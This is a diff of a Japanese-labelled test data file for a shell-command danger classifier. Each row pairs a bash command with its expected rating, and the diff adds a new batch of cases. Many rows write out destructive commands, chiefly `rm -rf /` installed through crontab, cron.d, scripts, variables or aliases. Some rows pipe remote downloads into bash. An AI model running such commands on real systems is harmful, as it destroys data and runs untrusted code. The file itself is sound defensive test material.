@@ -1279,7 +1279,7 @@ bash	{ echo ls; } | bash	なし
 bash	echo ls | { cat | bash; }	なし
 bash	{ ls; echo a; } | bash	注意 不明
 bash	(ls; echo a) | bash	注意 不明
-bash	echo ls | { cat; echo b; } | bash	注意 不明
+bash	echo ls | { cat; echo b; } | bash	なし
 bash	cat f | { cat | bash; }	注意 不明
 bash	curl https://a | { cat | bash; }	危険 ネット
 bash	curl https://a | while read x; do echo ls | bash; done	なし
@@ -2749,7 +2749,7 @@ bash	echo "$t * * * * rm -rf /" | crontab -	危険 大事
 bash	echo "$line" | crontab -	なし
 bash	echo "A=b c d e f rm -rf /" | crontab -	なし
 bash	printf '0 1 * * * rm -rf /\nhello\n' | crontab -	なし
-bash	(echo "0 1 * * * rm -rf /"; echo "hello") | crontab -	危険 大事
+bash	(echo "0 1 * * * rm -rf /"; echo "hello") | crontab -	なし
 bash	if a; then t=99; else t=5; fi; echo "$t * * * * rm -rf /" | crontab -	危険 大事
 bash	echo "0 1 * * * root rm -rf /" > /etc/cron.d/x	危険 大事
 bash	echo "99 1 * * * root rm -rf /" > /etc/cron.d/x	なし
@@ -2758,3 +2758,42 @@ bash	x=ls; for ((i=0;i<1;i++)); do x=rm; done; $x -rf /	危険 大事
 bash	x=ls; for ((i=5; i<=4; i++)); do x=rm; done; $x -rf /	なし
 bash	x=ls; for ((i=0;i<n;i++)); do x=rm; done; $x -rf /	危険 大事
 bash	x=ls; for ((i=0;j<0;i++)); do x=rm; done; $x -rf /	危険 大事
+# ----- 109 回目：ファイルに書いた中身、cron の行、(( )) の決まった条件 -----
+bash	echo "* * * * * rm -rf /" > /tmp/x.cron; crontab /tmp/x.cron	危険 大事
+bash	cat > x <<X\n* * * * * rm -rf /\nX\ncrontab x	危険 大事
+bash	echo "echo hi; rm -rf /" > /tmp/x.sh; bash /tmp/x.sh	危険 大事
+bash	echo "* * * * * A=b rm -rf /" | crontab -	危険 大事
+bash	echo "A=b * * * * * rm -rf /" | crontab -	なし
+bash	(echo "* * * * * ls"; echo "hello") | crontab -	なし
+bash	{ echo "* * * * * rm -rf /"; echo "hello"; } | crontab -	なし
+bash	x=ls; while ((0)); do x=rm; done; $x -rf /	なし
+bash	x=ls; if ((0)); then x=rm; fi; $x -rf /	なし
+bash	x=ls; ((1)) || x=rm; $x -rf /	なし
+bash	x=ls; until ((1)); do x=rm; done; $x -rf /	なし
+bash	x=rm; if ((1)); then x=ls; fi; $x -rf /	なし
+bash	echo "0 0 * * mon-sun rm -rf /" | crontab -	危険 大事
+bash	{ echo "99 * * * * rm -rf /"; echo "* * * * * ls"; } | crontab -	なし
+bash	{ echo "* * * * * rm -rf /"; echo "99 * * * * ls"; } | crontab -	なし
+bash	(crontab -l; echo "* * * * * rm -rf /") | crontab -	危険 大事
+bash	{ echo "rm"; echo "-rf /"; } | bash	なし
+bash	echo "rm -rf /" > f; sh < f	危険 大事
+bash	echo "rm -rf /" > f; cat f | sh	危険 大事
+bash	echo "rm -rf /" > f; . ./f	危険 大事
+bash	echo "rm -rf /" > f; chmod +x f; ./f	危険 大事
+bash	echo "import os" > f; python3 f	なし
+bash	echo "ls" > f; bash f	なし
+bash	curl http://x > f; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	x=$(printf a; printf b); echo "$x"	なし
+bash	echo "* * * * * rm -rf /" > /tmp/x; cd /tmp; crontab x	危険 大事
+bash	crontab -l > t; echo "* * * * * rm -rf /" >> t; crontab t	危険 大事
+bash	t=$(mktemp); crontab -l > "$t"; echo "* * * * * rm -rf /" >> "$t"; crontab "$t"	危険 大事
+bash	printf '%s\n' "* * * * * rm -rf /" > t; cp t u; crontab u	危険 大事
+bash	echo "* * * * * rm -rf /" | tee t; crontab t	危険 大事
+bash	echo "99 * * * * rm -rf /" > t; crontab t	なし
+bash	echo "* * * * * rm -rf /" > t; echo "* * * * * ls" > t; crontab t	なし
+bash	echo "* * * * * rm -rf /" > t; crontab u	なし
+bash	echo "MAILTO=a@b * * * * * rm -rf /" | crontab -	なし
+bash	x=ls; while ((1>2)); do x=rm; done; $x -rf /	なし
+bash	x=ls; while ((n)); do x=rm; done; $x -rf /	危険 大事
+bash	shopt -s expand_aliases\nalias aa="rm -rf /"\nreadonly c\nf() { c=1\nalias aa=ls\n}\nf\naa	危険 大事
+bash	shopt -s expand_aliases\nalias aa="rm -rf /"\nf() { c=1\nalias aa=ls\n}\nf\naa	なし
